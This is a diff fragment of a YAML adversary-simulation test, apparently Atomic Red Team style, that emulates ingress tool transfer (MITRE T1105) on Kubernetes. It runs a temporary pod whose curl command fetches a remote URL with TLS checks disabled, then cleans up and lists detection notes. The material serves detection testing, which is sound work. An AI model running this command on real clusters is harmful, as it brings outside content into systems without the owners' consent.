+        default: curlimages/curl
+    dependencies:
+      - check: command -v kubectl >/dev/null 2>&1 && kubectl auth can-i create pods >/dev/null 2>&1
+        shell: bash
+        description: kubectl is installed and the current context may create pods
+    execute:
+      shell: bash
+      command: |
+        out=$(kubectl run "#{pod_name}" --image="#{image_name}" --restart=Never --rm -i --quiet --command -- sh -c 'curl -ksL #{remote_url}; echo SIMTEST_CURL_EXIT=$?' 2>&1)
+        echo "$out"
+        echo "$out" | grep -q "SIMTEST_CURL_EXIT=" || { echo "curl did not run in the pod" >&2; exit 1; }
+    success_criteria: The pod starts and curl runs inside it.
+    cleanup:
+      shell: bash
+      command: kubectl delete pod "#{pod_name}" --ignore-not-found --wait=false >/dev/null 2>&1 || true
+      verify: '! kubectl get pod "#{pod_name}" >/dev/null 2>&1'
+    analyst_notes:
+      triage: Kubernetes audit logs for kubectl run with curl images; egress from pods to unexpected domains; curl
+        -k in container logs.
+      false_positives: Developers debugging from pods.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
